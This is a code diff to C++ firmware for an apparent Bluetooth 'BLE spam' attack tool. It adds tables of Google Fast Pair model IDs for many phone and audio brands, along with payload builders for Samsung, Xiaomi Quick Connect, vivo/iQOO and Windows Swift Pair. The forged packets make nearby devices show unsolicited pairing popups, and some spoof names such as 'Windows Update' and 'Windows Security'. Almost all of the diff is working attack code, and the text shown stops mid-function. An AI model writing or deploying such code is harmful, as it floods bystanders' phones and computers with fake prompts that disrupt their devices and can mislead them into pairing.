@@ -760,10 +760,134 @@ static const BleSpamAppleDevice BLE_SPAM_APPLE_ACTION_DEVICES[] = {
     {"Setup New iPad",      "Setup New iPad"    }
 };
 
-// Every device list ends with a "Random / All" entry (spams all devices/presets
-// of that attack type mixed together). Indices:
-static const char *BLE_SPAM_ANDROID_DEVICES[] = {"Pixel Fast Pair", "Generic Android Alert", "Random / All"};
-// Windows: indices 0..5 are presets, 6 = Random / All, then saved custom names, then "+ Add New Custom Name"
+// Android brand profiles. The enum value is the index in BLE_SPAM_ANDROID_DEVICES.
+// Each brand sends its own Fast Pair model IDs plus vendor-specific payloads
+// where available (Samsung EasySetup, Xiaomi Quick Connect, vivo/iQOO TWS).
+enum BleSpamAndroidBrand {
+    ANDROID_BRAND_ALL = 0, // mix every brand + Samsung/Xiaomi/vivo payloads
+    ANDROID_BRAND_SAMSUNG,
+    ANDROID_BRAND_PIXEL,
+    ANDROID_BRAND_XIAOMI,
+    ANDROID_BRAND_REDMI,
+    ANDROID_BRAND_POCO,
+    ANDROID_BRAND_REALME,
+    ANDROID_BRAND_OPPO,
+    ANDROID_BRAND_ONEPLUS,
+    ANDROID_BRAND_VIVO,
+    ANDROID_BRAND_IQOO,
+    ANDROID_BRAND_NOKIA,
+    ANDROID_BRAND_TECNO,
+    ANDROID_BRAND_ALCATEL,
+    ANDROID_BRAND_ZTE,
+    ANDROID_BRAND_MOTOROLA,
+    ANDROID_BRAND_NOTHING,
+    ANDROID_BRAND_HONOR,
+    ANDROID_BRAND_SONY,
+    ANDROID_BRAND_JBL,
+    ANDROID_BRAND_BOSE,
+    ANDROID_BRAND_ANKER,
+    ANDROID_BRAND_LG,
+    ANDROID_BRAND_GENERIC,
+    ANDROID_BRAND_COUNT
+};
+
+static const char *BLE_SPAM_ANDROID_DEVICES[ANDROID_BRAND_COUNT] = {
+    "All Brands (Random)", "Samsung",        "Google Pixel",   "Xiaomi",         "Redmi",
+    "POCO",                "Realme",         "OPPO",           "OnePlus",        "Vivo",
+    "iQOO",                "Nokia",          "Tecno / Infinix","Alcatel / TCL",  "ZTE / Nubia",
+    "Motorola",            "Nothing",        "Honor / Huawei", "Sony",           "JBL",
+    "Bose",                "Anker / soundcore", "LG",          "Generic Android"
+};
+
+// Google Fast Pair model IDs grouped by phone/audio brand. A valid Fast Pair
+// model ID makes Android (with Google Play Services) show the "New device
+// nearby" popup; selecting a brand picks that brand's models.
+static const uint32_t BLE_SPAM_FP_PIXEL[] = {
+    0x0582FD, 0x92BBBD, 0x000006, 0x8D5B67, 0x8B66AB, 0x9ADB11,
+    0xC8E228, 0xD87A3E, 0x567679, 0x989D0A, 0xE64CC6, 0xDA9B43
+};
+static const uint32_t BLE_SPAM_FP_SAMSUNG[] = {
+    0x0577B1, 0x05A9BC, 0x06AE20, 0x915CFA, 0x89BAD5, 0x8E1996,
+    0xA8CAAD, 0x8D16EA, 0x9D7D42, 0xE4E457, 0x99F098, 0x00000C
+};
+static const uint32_t BLE_SPAM_FP_XIAOMI[] = {0xDEEA86};
+static const uint32_t BLE_SPAM_FP_REDMI[] = {0xD90617, 0xC8C641, 0x612907};
+static const uint32_t BLE_SPAM_FP_POCO[] = {0xE6E8B8};
+static const uint32_t BLE_SPAM_FP_REALME[] = {0x8C6B6A, 0x8CD10F, 0xD8F4E8, 0xD5C6CE};
+static const uint32_t BLE_SPAM_FP_OPPO[] = {0x06C197};
+static const uint32_t BLE_SPAM_FP_ONEPLUS[] = {0xE07634, 0xF1A234};
+static const uint32_t BLE_SPAM_FP_NOKIA[] = {0xA8A00E, 0x6B9304, 0x8BB0A0};
+// Tecno/Infinix belong to Transsion; oraimo is the same vendor family.
+static const uint32_t BLE_SPAM_FP_TECNO[] = {0x6B8C65, 0xA8845A, 0x21A04E, 0x614199, 0x99D7EA};
+// Alcatel is TCL; use TCL MOVEAUDIO Fast Pair models.
+static const uint32_t BLE_SPAM_FP_ALCATEL[] = {0x02E2A9, 0x9128CB};
+static const uint32_t BLE_SPAM_FP_MOTOROLA[] = {0x03C99C, 0x9A408A, 0xD5B5F7};
+static const uint32_t BLE_SPAM_FP_NOTHING[] = {0xE6B2D4, 0x9B4B6A, 0xDEE8C0};
+static const uint32_t BLE_SPAM_FP_HONOR[] = {0xE57B57}; // "Super Device"
+static const uint32_t BLE_SPAM_FP_SONY[] = {
+    0xD446A7, 0x2D7A23, 0x8A8F23, 0xE5B4B0, 0x5C7CDC, 0x9CB5F3, 0xD8F3BA,
+    0x5CC938, 0x5CC90A, 0x5CC91E, 0x5CC932, 0x5CC93C, 0x5CC940, 0x0DC95C,
+    0x01EEB4, 0x058D08, 0x07A41C, 0x1E955B, 0x917E46, 0x1F181A
+};
+static const uint32_t BLE_SPAM_FP_JBL[] = {
+    0xF52494, 0x718FA4, 0x821F66, 0x02D886, 0x02DD4F, 0x02F637, 0x038CC7,
+    0x04ACFC, 0x04AFB8, 0x054B2D, 0x05C452, 0x0660D7, 0x05A963, 0xF00200,
+    0x0102F0, 0xF00209, 0x0103F0, 0x0903F0
+};
+static const uint32_t BLE_SPAM_FP_BOSE[] = {
+    0xF00000, 0x0100F0, 0x0000F0, 0xCD8256, 0xA7E52B, 0xDF9BA4, 0x5BACD6, 0x8A31B7
+};
+static const uint32_t BLE_SPAM_FP_ANKER[] = {
+    0x008F7D, 0x06D8FC, 0x72FB00, 0xCB529D, 0x9CB881, 0xE020C1, 0xCB2FE7, 0xDEDD6F, 0xDA0F83
+};
+static const uint32_t BLE_SPAM_FP_LG[] = {
+    0x001000, 0xF00300, 0x0003F0, 0xF00301, 0x0103F0, 0xF00305, 0x0503F0,
+    0xF00309, 0x0903F0, 0x91BD38, 0x9AEEA4, 0xD6C195, 0x9CD0F3, 0x5C4A7E,
+    0xDB8AC7, 0x92255E, 0x625740, 0x8E14D7, 0xD69B2B
+};
+#define BLE_SPAM_FP_COUNT(a) ((int)(sizeof(a) / sizeof((a)[0])))
+
+// vivo / iQOO TWS model IDs (manufacturer data 0x0837 + service UUID 0x8486).
+// Values above 254 use the extended encoding (payload[13]=0xFF, [16..17]=LE model).
+static const uint16_t BLE_SPAM_VIVO_MODELS[] = {
+    0,   1,   16,  17,  28,  29,  32,  33,  48,  49,  60,  61,  64,  65,  72,  73,
+    112, 113, 120, 121, 128, 129, 156, 157, 158, 168, 169, 170, 192, 193, 194, 196,
+    197, 204, 205, 206, 256, 257, 260, 261, 272, 273, 274, 275, 276, 277, 278
+};
+static const uint16_t BLE_SPAM_IQOO_MODELS[] = {68, 69, 96, 97, 98};
+static const char *BLE_SPAM_VIVO_GAMEPADS[] = {"vivo_a1b2c3", "vivo_3f9a2c", "vivo_00ff11"};
+static const char *BLE_SPAM_IQOO_GAMEPADS[] = {"iQOO_a1b2c3d", "iQOO_9f8e7d6", "iQOO_iGP2031"};
+
+// Windows: versions 0..6, then Random / All, then fun presets, then saved custom
+// names, then "+ Add New Custom Name".
+// Win 10/11 get Swift Pair popups; Win 8/8.1 have BLE but no Swift Pair (the
+// device shows up in the Bluetooth device list); Win XP/Vista/7 have no native
+// BLE at all, so those entries only emit a named BLE beacon.
+static const char *BLE_SPAM_WINDOWS_VERSIONS[] = {
+    "Win 11 SwiftPair", "Win 10 SwiftPair", "Win 8.1 BLE list", "Win 8 BLE list",
+    "Win 7 (no BLE)",   "Win Vista (no BLE)", "Win XP (no BLE)"
+};
+#define BLE_SPAM_WINDOWS_VERSION_COUNT ((int)(sizeof(BLE_SPAM_WINDOWS_VERSIONS) / sizeof(BLE_SPAM_WINDOWS_VERSIONS[0])))
+#define BLE_SPAM_WINDOWS_RANDOM_IDX BLE_SPAM_WINDOWS_VERSION_COUNT
+
+static const char *BLE_SPAM_WIN11_NAMES[] = {
+    "Windows 11 PC", "Surface Pro 11", "Surface Laptop 7", "Surface Headphones 2",
+    "Surface Pen 2", "Xbox Controller", "Windows 11 Update", "Windows Security",
+    "Surface Earbuds", "Microsoft Modern Mouse"
+};
+static const char *BLE_SPAM_WIN10_NAMES[] = {
+    "Windows 10 PC", "Surface Pro 7", "Surface Laptop 3", "Surface Earbuds",
+    "Surface Headphones", "Surface Mobile Mouse", "Microsoft Arc Mouse",
+    "Windows Update", "Surface Go 3", "Microsoft Bluetooth Keyboard"
+};
+static const char *BLE_SPAM_WIN81_NAMES[] = {
+    "Windows 8.1 PC", "Windows 8.1 Tablet", "BT Keyboard", "BT Mouse", "Windows 8.1 Phone"
+};
+static const char *BLE_SPAM_WIN8_NAMES[] = {"Windows 8 PC", "Windows 8 Tablet", "BT Keyboard", "BT Mouse"};
+static const char *BLE_SPAM_WIN7_NAMES[] = {"Windows 7 PC", "Windows 7 Laptop", "BT Keyboard", "BT Mouse"};
+static const char *BLE_SPAM_WINVISTA_NAMES[] = {"Windows Vista PC", "Windows Vista Laptop", "BT Keyboard"};
+static const char *BLE_SPAM_WINXP_NAMES[] = {"Windows XP PC", "Windows XP Laptop", "BT Keyboard"};
+
 static const char *BLE_SPAM_WINDOWS_PRESETS[] = {
     "Generic Swift Pair",
     "Never Gonna Give You Up",
@@ -782,7 +906,6 @@ static const char *BLE_SPAM_SAMSUNG_DEVICES[] = {
 };
 
 // Special sentinel indices
-#define BLE_SPAM_ANDROID_RANDOM_IDX 2
 #define BLE_SPAM_SAMSUNG_GENERIC_IDX 2
 #define BLE_SPAM_SAMSUNG_RANDOM_IDX 3
 
@@ -1181,11 +1304,12 @@ static int bleSpamGetDeviceCount(BleSpamAttackType type) {
         case BLE_SPAM_ATTACK_APPLE_NOT_YOUR_DEVICE:
             return APPLE_PROXIMITY_DEVICE_COUNT + 1; // + Random / All
         case BLE_SPAM_ATTACK_ANDROID_ALERT:
-            return sizeof(BLE_SPAM_ANDROID_DEVICES) / sizeof(BLE_SPAM_ANDROID_DEVICES[0]); // incl. Random / All
+            return ANDROID_BRAND_COUNT;
         case BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR: {
-            // presets + Random / All + saved custom names + "+ Add New Custom Name"
+            // versions + Random / All + presets + saved custom names + "+ Add New Custom Name"
             std::vector<String> saved = bleSpamLoadCustomNames("bs_sp");
-            return (int)(sizeof(BLE_SPAM_WINDOWS_PRESETS) / sizeof(BLE_SPAM_WINDOWS_PRESETS[0])) + 1 +
+            return BLE_SPAM_WINDOWS_VERSION_COUNT + 1 +
+                   (int)(sizeof(BLE_SPAM_WINDOWS_PRESETS) / sizeof(BLE_SPAM_WINDOWS_PRESETS[0])) +
                    (int)saved.size() + 1;
         }
         case BLE_SPAM_ATTACK_SAMSUNG:
@@ -1223,17 +1347,19 @@ static const char *bleSpamGetDeviceName(BleSpamAttackType type, int index) {
             return "Apple";
         }
         case BLE_SPAM_ATTACK_ANDROID_ALERT:
-            if (index >= 0 &&
-                index < (int)(sizeof(BLE_SPAM_ANDROID_DEVICES) / sizeof(BLE_SPAM_ANDROID_DEVICES[0])))
-                return BLE_SPAM_ANDROID_DEVICES[index];
+            if (index >= 0 && index < ANDROID_BRAND_COUNT) return BLE_SPAM_ANDROID_DEVICES[index];
             return "Android";
         case BLE_SPAM_ATTACK_WINDOWS_SWIFT_PAIR: {
+            int nVersions = BLE_SPAM_WINDOWS_VERSION_COUNT;
             int nPresets = (int)(sizeof(BLE_SPAM_WINDOWS_PRESETS) / sizeof(BLE_SPAM_WINDOWS_PRESETS[0]));
-            if (index >= 0 && index < nPresets) return BLE_SPAM_WINDOWS_PRESETS[index];
-            if (index == nPresets) return "Random / All";
+            if (index >= 0 && index < nVersions) return BLE_SPAM_WINDOWS_VERSIONS[index];
+            if (index == nVersions) return "Random / All";
+            int presetBase = nVersions + 1;
+            if (index >= presetBase && index < presetBase + nPresets)
+                return BLE_SPAM_WINDOWS_PRESETS[index - presetBase];
             // saved custom names
             std::vector<String> saved = bleSpamLoadCustomNames("bs_sp");
-            int savedBase = nPresets + 1;
+            int savedBase = presetBase + nPresets;
             int addNewIdx = savedBase + (int)saved.size();
             if (index >= savedBase && index < addNewIdx) {
                 strncpy(
@@ -1432,6 +1558,360 @@ static bool bleSpamBuildAppleContinuityAdvertisement(BLEAdvertisementData &adver
     return true;
 }
 
+// ============================================================================
+// Brand payload builders (Android brands, Xiaomi, vivo/iQOO, Windows versions)
+// ============================================================================
+
+static bool bleSpamBuildFastPair(uint32_t model, BLEAdvertisementData &advertisementData) {
+    uint8_t data[14] = {
+        0x03, 0x03, 0x2C, 0xFE, 0x06, 0x16, 0x2C, 0xFE,
+        (uint8_t)((model >> 16) & 0xFF),
+        (uint8_t)((model >> 8) & 0xFF),
+        (uint8_t)(model & 0xFF),
+        0x02, 0x0A,
+        (uint8_t)((int)(bleSpamNextRand64() % 120) - 100)
+    };
+    advertisementData = BLEAdvertisementData();
+    advertisementData.addData(data, sizeof(data));
+    advertisementData.setFlags(0x06);
+    return true;
+}
+
+static bool bleSpamBuildSamsungPayload(int deviceIndex, BLEAdvertisementData &advertisementData) {
+    // Device list: 0=Galaxy Buds, 1=Galaxy Watch, 2=Generic Samsung, 3=Random / All
+    BLEAdvertisementData AdvData = BLEAdvertisementData();
+    bool sendBuds;
+    if (deviceIndex == BLE_SPAM_SAMSUNG_GENERIC_IDX || deviceIndex == BLE_SPAM_SAMSUNG_RANDOM_IDX) {
+        // Generic / Random / All — pick randomly each packet
+        sendBuds = (random(2) == 0);
+    } else if (deviceIndex == 0) {
+        sendBuds = true; // Galaxy Buds
+    } else {
+        sendBuds = false; // Galaxy Watch
+    }
+
+    if (sendBuds) {
+        uint32_t model = samsung_buds_models[random(samsung_buds_count)];
+        uint8_t Buds_Data[31];
+        uint8_t bi = 0;
+        Buds_Data[bi++] = 27;
+        Buds_Data[bi++] = 0xFF;
+        Buds_Data[bi++] = 0x75;
+        Buds_Data[bi++] = 0x00;
+        Buds_Data[bi++] = 0x42;
+        Buds_Data[bi++] = 0x09;
+        Buds_Data[bi++] = 0x81;
+        Buds_Data[bi++] = 0x02;
+        Buds_Data[bi++] = 0x14;
+        Buds_Data[bi++] = 0x15;
+        Buds_Data[bi++] = 0x03;
+        Buds_Data[bi++] = 0x21;
+        Buds_Data[bi++] = 0x01;
+        Buds_Data[bi++] = 0x09;
+        Buds_Data[bi++] = (model >> 16) & 0xFF;
+        Buds_Data[bi++] = (model >> 8) & 0xFF;
+        Buds_Data[bi++] = 0x01;
+        Buds_Data[bi++] = model & 0xFF;
+        Buds_Data[bi++] = 0x06;
+        Buds_Data[bi++] = 0x3C;
+        Buds_Data[bi++] = 0x94;
+        Buds_Data[bi++] = 0x8E;
+        Buds_Data[bi++] = 0x00;
+        Buds_Data[bi++] = 0x00;
+        Buds_Data[bi++] = 0x00;
+        Buds_Data[bi++] = 0x00;
+        Buds_Data[bi++] = 0xC7;
+        Buds_Data[bi++] = 0x00;
+        // Trailing truncated record (length=0x10 claimed, only 2 data
+        // bytes present) — ported from the Flipper Zero ble_spam app.
+        // Real Galaxy Buds advertise this stub second record; without
+        // it Samsung's scanner doesn't recognize the packet.
+        Buds_Data[bi++] = 0x10;
+        Buds_Data[bi++] = 0xFF;
+        Buds_Data[bi++] = 0x75;
+        AdvData.addData(Buds_Data, bi);
+        // Buds_Data already fills the full 31-byte legacy adv payload;
+        // there's no room left for a Flags AD element, so don't add one
+        // here (setFlags would just fail with "Data length exceeded").
+    } else {
+        uint8_t model = watch_models[random(watch_models_count)].value;
+        uint8_t Watch_Data[15] = {
+            0x0E, 0xFF, 0x75, 0x00, 0x01, 0x00, 0x02, 0x00, 0x01, 0x01, 0xFF, 0x00, 0x00, 0x43, model
+        };
+        AdvData.addData(Watch_Data, 15);
+        AdvData.setFlags(0x06);
+    }
+    advertisementData = AdvData;
+    return true;
+}
+
+// Xiaomi Quick Connect (MIUI/HyperOS popup), company 0x038F. 31-byte legacy AD.
+static bool bleSpamBuildXiaomiQuickConnect(BLEAdvertisementData &advertisementData) {
+    uint8_t buf[31];
+    uint8_t i = 0;
+    buf[i++] = 0x02;
+    buf[i++] = 0x01;
+    buf[i++] = 0x06;
+    buf[i++] = 0x1B; // 1 + 2 + 24
+    buf[i++] = 0xFF;
+    buf[i++] = 0x8F;
+    buf[i++] = 0x03; // company ID 0x038F
+    uint8_t data[24];
+    uint8_t d = 0;
+    data[d++] = 0x16;
+    data[d++] = 0x01;
+    data[d++] = 0x20;
+    data[d++] = 0xA1;
+    data[d++] = (bleSpamNextRand64() % 2 == 0) ? 0x42 : 0x4E;
+    static const uint8_t middle[] = {0x17, 0x0A, 0x00, 0x00, 0x00, 0x00, 0x88, 0x50, 0x11, 0xB1, 0xFF};
+    memcpy(&data[d], middle, sizeof(middle));
+    d += sizeof(middle);
+    uint16_t value = 0x0320 + (uint16_t)(bleSpamNextRand64() % (0x0350 - 0x0320 + 1));
+    data[d++] = (uint8_t)(value >> 8);
+    data[d++] = (uint8_t)(value & 0xFF);
+    for (int z = 0; z < 6; z++) data[d++] = 0x00;
+    memcpy(&buf[i], data, sizeof(data));
+    i += sizeof(data);
+    advertisementData = BLEAdvertisementData();
+    advertisementData.addData(buf, i);
+    return true;
+}
+
+static uint32_t bleSpamVivoModelUntil = 0;
+static uint16_t bleSpamVivoModel = 0;
+static uint32_t bleSpamIqooModelUntil = 0;
+static uint16_t bleSpamIqooModel = 68;
+
+// vivo/iQOO TWS earbuds popup: company 0x0837 + service UUID 0x8486.
+// One model is kept for 3-5 s (dwell) like the reference implementation.
+static bool bleSpamBuildVivoEarbuds(bool iqoo, BLEAdvertisementData &advertisementData) {
+    const uint16_t *models = iqoo ? BLE_SPAM_IQOO_MODELS : BLE_SPAM_VIVO_MODELS;
+    int count = iqoo ? BLE_SPAM_FP_COUNT(BLE_SPAM_IQOO_MODELS) : BLE_SPAM_FP_COUNT(BLE_SPAM_VIVO_MODELS);
+    uint32_t &until = iqoo ? bleSpamIqooModelUntil : bleSpamVivoModelUntil;
+    uint16_t &current = iqoo ? bleSpamIqooModel : bleSpamVivoModel;
+    uint32_t now = millis();
+    if (until == 0 || (int32_t)(now - until) >= 0) {
+        current = models[random(count)];
+        until = now + 3000 + (uint32_t)random(2001);
+    }
+
+    uint8_t payload[18];
+    memset(payload, 0, sizeof(payload));
+    payload[0] = 0x08;
+    payload[1] = 0x02;
+    payload[8] = 0x0B;
+    payload[9] = (uint8_t)(10 + (bleSpamNextRand64() % 91));
+    payload[10] = (uint8_t)(10 + (bleSpamNextRand64() % 91));
+    payload[11] = (uint8_t)(10 + (bleSpamNextRand64() % 91));
+    payload[12] = 0x00;
+    if (current <= 254) {
+        payload[13] = (uint8_t)current;
+        payload[14] = (uint8_t)bleSpamNextRand64();
+        payload[15] = (uint8_t)bleSpamNextRand64();
+        payload[16] = (uint8_t)bleSpamNextRand64();
+        payload[17] = (uint8_t)bleSpamNextRand64();
+    } else {
+        payload[13] = 0xFF;
+        payload[14] = (uint8_t)bleSpamNextRand64();
+        payload[15] = (uint8_t)bleSpamNextRand64();
+        payload[16] = (uint8_t)(current & 0xFF);
+        payload[17] = (uint8_t)((current >> 8) & 0xFF);
+    }
+
+    uint8_t buf[31];
+    uint8_t i = 0;
+    buf[i++] = 0x02;
+    buf[i++] = 0x01;
+    buf[i++] = 0x06;
+    buf[i++] = 0x03;
+    buf[i++] = 0x03;
+    buf[i++] = 0x86;
+    buf[i++] = 0x84; // 16-bit service UUID 0x8486
+    buf[i++] = 0x15; // 1 + 2 + 18
+    buf[i++] = 0xFF;
+    buf[i++] = 0x37;
+    buf[i++] = 0x08; // company ID 0x0837
+    memcpy(&buf[i], payload, sizeof(payload));
+    i += sizeof(payload);
+    advertisementData = BLEAdvertisementData();
+    advertisementData.addData(buf, i);
+    return true;
+}
+
+// vivo/iQOO gamepad popup: HID service UUID 0x1812 + device name.
+static bool bleSpamBuildVivoGamepad(bool iqoo, BLEAdvertisementData &advertisementData) {
+    const char *name;
+    if (iqoo)
+        name = BLE_SPAM_IQOO_GAMEPADS[random(BLE_SPAM_FP_COUNT(BLE_SPAM_IQOO_GAMEPADS))];
+    else
+        name = BLE_SPAM_VIVO_GAMEPADS[random(BLE_SPAM_FP_COUNT(BLE_SPAM_VIVO_GAMEPADS))];
+
+    uint8_t buf[31];
+    uint8_t i = 0;
+    buf[i++] = 0x02;
+    buf[i++] = 0x01;
+    buf[i++] = 0x06;
+    buf[i++] = 0x03;
+    buf[i++] = 0x03;
+    buf[i++] = 0x12;
+    buf[i++] = 0x18; // HID service UUID 0x1812
+    size_t len = strlen(name);
+    if (len > 20) len = 20;
+    buf[i++] = (uint8_t)(len + 1);
+    buf[i++] = 0x09;
+    memcpy(&buf[i], name, len);
+    i += len;
+    advertisementData = BLEAdvertisementData();
+    advertisementData.addData(buf, i);
+    return true;
+}
+
+static bool bleSpamGetBrandFastPairList(int brand, const uint32_t *&models, int &count) {
+    switch (brand) {
+        case ANDROID_BRAND_PIXEL: models = BLE_SPAM_FP_PIXEL; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_PIXEL); return true;
+        case ANDROID_BRAND_SAMSUNG: models = BLE_SPAM_FP_SAMSUNG; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_SAMSUNG); return true;
+        case ANDROID_BRAND_XIAOMI: models = BLE_SPAM_FP_XIAOMI; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_XIAOMI); return true;
+        case ANDROID_BRAND_REDMI: models = BLE_SPAM_FP_REDMI; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_REDMI); return true;
+        case ANDROID_BRAND_POCO: models = BLE_SPAM_FP_POCO; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_POCO); return true;
+        case ANDROID_BRAND_REALME: models = BLE_SPAM_FP_REALME; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_REALME); return true;
+        case ANDROID_BRAND_OPPO: models = BLE_SPAM_FP_OPPO; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_OPPO); return true;
+        case ANDROID_BRAND_ONEPLUS: models = BLE_SPAM_FP_ONEPLUS; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_ONEPLUS); return true;
+        case ANDROID_BRAND_NOKIA: models = BLE_SPAM_FP_NOKIA; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_NOKIA); return true;
+        case ANDROID_BRAND_TECNO: models = BLE_SPAM_FP_TECNO; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_TECNO); return true;
+        case ANDROID_BRAND_ALCATEL: models = BLE_SPAM_FP_ALCATEL; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_ALCATEL); return true;
+        case ANDROID_BRAND_MOTOROLA: models = BLE_SPAM_FP_MOTOROLA; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_MOTOROLA); return true;
+        case ANDROID_BRAND_NOTHING: models = BLE_SPAM_FP_NOTHING; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_NOTHING); return true;
+        case ANDROID_BRAND_HONOR: models = BLE_SPAM_FP_HONOR; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_HONOR); return true;
+        case ANDROID_BRAND_SONY: models = BLE_SPAM_FP_SONY; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_SONY); return true;
+        case ANDROID_BRAND_JBL: models = BLE_SPAM_FP_JBL; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_JBL); return true;
+        case ANDROID_BRAND_BOSE: models = BLE_SPAM_FP_BOSE; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_BOSE); return true;
+        case ANDROID_BRAND_ANKER: models = BLE_SPAM_FP_ANKER; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_ANKER); return true;
+        case ANDROID_BRAND_LG: models = BLE_SPAM_FP_LG; count = BLE_SPAM_FP_COUNT(BLE_SPAM_FP_LG); return true;
+        default: return false;
+    }
+}
+
+static bool bleSpamBuildAndroidBrand(int brand, BLEAdvertisementData &ad) {
+    if (brand == ANDROID_BRAND_ALL) {
+        int pick = random(100);
+        if (pick < 20) return bleSpamBuildSamsungPayload(BLE_SPAM_SAMSUNG_GENERIC_IDX, ad);
+        if (pick < 32) return bleSpamBuildXiaomiQuickConnect(ad);
+        if (pick < 44) return bleSpamBuildVivoEarbuds(false, ad);
+        if (pick < 52) return bleSpamBuildVivoEarbuds(true, ad);
+        if (pick < 90) {
+            static const int fpBrands[] = {
+                ANDROID_BRAND_PIXEL, ANDROID_BRAND_SAMSUNG, ANDROID_BRAND_XIAOMI, ANDROID_BRAND_REDMI,
+                ANDROID_BRAND_POCO, ANDROID_BRAND_REALME, ANDROID_BRAND_OPPO, ANDROID_BRAND_ONEPLUS,
+                ANDROID_BRAND_NOKIA, ANDROID_BRAND_TECNO, ANDROID_BRAND_ALCATEL, ANDROID_BRAND_MOTOROLA,
+                ANDROID_BRAND_NOTHING, ANDROID_BRAND_HONOR, ANDROID_BRAND_SONY, ANDROID_BRAND_JBL,
+                ANDROID_BRAND_BOSE, ANDROID_BRAND_ANKER, ANDROID_BRAND_LG
+            };
+            int b = fpBrands[random(BLE_SPAM_FP_COUNT(fpBrands))];
+            const uint32_t *models = nullptr;
+            int count = 0;
+            if (bleSpamGetBrandFastPairList(b, models, count) && count > 0)
+                return bleSpamBuildFastPair(models[random(count)], ad);
+        }
+        ad = GetUniversalAdvertisementData(Google);
+        ad.setFlags(0x06);
+        return true;
+    }
+    switch (brand) {
+        case ANDROID_BRAND_SAMSUNG:
+            if (random(4) != 0) return bleSpamBuildSamsungPayload(BLE_SPAM_SAMSUNG_GENERIC_IDX, ad);
+            break;
+        case ANDROID_BRAND_XIAOMI:
+            if (random(2) == 0) return bleSpamBuildXiaomiQuickConnect(ad);
+            break;
+        case ANDROID_BRAND_REDMI:
+        case ANDROID_BRAND_POCO:
+            if (random(5) < 2) return bleSpamBuildXiaomiQuickConnect(ad);
+            break;
+        case ANDROID_BRAND_VIVO:
+            if (random(5) == 0) return bleSpamBuildVivoGamepad(false, ad);
+            return bleSpamBuildVivoEarbuds(false, ad);
+        case ANDROID_BRAND_IQOO:
+            if (random(5) == 0) return bleSpamBuildVivoGamepad(true, ad);
+            return bleSpamBuildVivoEarbuds(true, ad);
+        case ANDROID_BRAND_HONOR:
+            if (random(2) == 0) {
+                ad = GetUniversalAdvertisementData(Google);
+                ad.setFlags(0x06);
+                return true;
+            }
+            break;
+        default: break;
+    }
+    const uint32_t *models = nullptr;
+    int count = 0;
+    if (bleSpamGetBrandFastPairList(brand, models, count) && count > 0)
+        return bleSpamBuildFastPair(models[random(count)], ad);
+    // ZTE/Nubia and Generic Android: no public brand-specific model IDs, use the
+    // general Fast Pair pool (any valid model triggers the Android popup).
+    ad = GetUniversalAdvertisementData(Google);
+    ad.setFlags(0x06);
+    return true;
+}
+
+static const char *bleSpamPickName(const char *const *names, int count) { return names[random(count)]; }
+
+static bool bleSpamBuildWindowsSwiftPair(const char *name, BLEAdvertisementData &advertisementData) {
+    advertisementData = GetUniversalAdvertisementData(Microsoft, String(name));
+    advertisementData.setFlags(0x06);
+    return true;
+}
+
+static bool bleSpamBuildNamedBeacon(const char *name, BLEAdvertisementData &advertisementData) {
+    uint8_t buf[31];
+    uint8_t i = 0;
+    buf[i++] = 0x02;
+    buf[i++] = 0x01;
+    buf[i++] = 0x06;
+    size_t len = strlen(name);
+    if (len > 26) len = 26;
+    buf[i++] = (uint8_t)(len + 1);
+    buf[i++] = 0x09;
+    memcpy(&buf[i], name, len);
+    i += len;
+    advertisementData = BLEAdvertisementData();
+    advertisementData.addData(buf, i);
+    return true;
+}
+
+static bool bleSpamBuildWindowsVersion(int version, BLEAdvertisementData &advertisementData) {
+    switch (version) {
+        case 0:
+            return bleSpamBuildWindowsSwiftPair(
+                bleSpamPickName(BLE_SPAM_WIN11_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WIN11_NAMES)), advertisementData
+            );
+        case 1:
+            return bleSpamBuildWindowsSwiftPair(
+                bleSpamPickName(BLE_SPAM_WIN10_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WIN10_NAMES)), advertisementData
+            );
+        case 2:
+            return bleSpamBuildNamedBeacon(
+                bleSpamPickName(BLE_SPAM_WIN81_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WIN81_NAMES)), advertisementData
+            );
+        case 3:
+            return bleSpamBuildNamedBeacon(
+                bleSpamPickName(BLE_SPAM_WIN8_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WIN8_NAMES)), advertisementData
+            );
+        case 4:
+            return bleSpamBuildNamedBeacon(
+                bleSpamPickName(BLE_SPAM_WIN7_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WIN7_NAMES)), advertisementData
+            );
+        case 5:
+            return bleSpamBuildNamedBeacon(
+                bleSpamPickName(BLE_SPAM_WINVISTA_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WINVISTA_NAMES)), advertisementData
+            );
+        case 6:
+            return bleSpamBuildNamedBeacon(
+                bleSpamPickName(BLE_SPAM_WINXP_NAMES, BLE_SPAM_FP_COUNT(BLE_SPAM_WINXP_NAMES)), advertisementData
+            );
+        default: return false;
+    }
+}
+
 static bool bleSpamBuildAdvertisementData(
     BleSpamAttackType attackType, int deviceIndex, BLEAdvertisementData &advertisementData
 ) {
@@ -1451,40 +1931,37 @@ static bool bleSpamBuildAdvertisementData(
             uint16_t deviceId = bleSpamResolveProximityDeviceId(deviceIndex);
             return buildAppleProximityPair(0x01, deviceId, advertisementData);
         }
-        case BLE_SPAM_ATTACK_ANDROID_ALERT: {
-            bool useSamsung = false;
-            if (deviceIndex == BLE_SPAM_ANDROID_RANDOM_IDX) {
-                // Random / All: mix Google Fast Pair and Samsung payloads each packet.
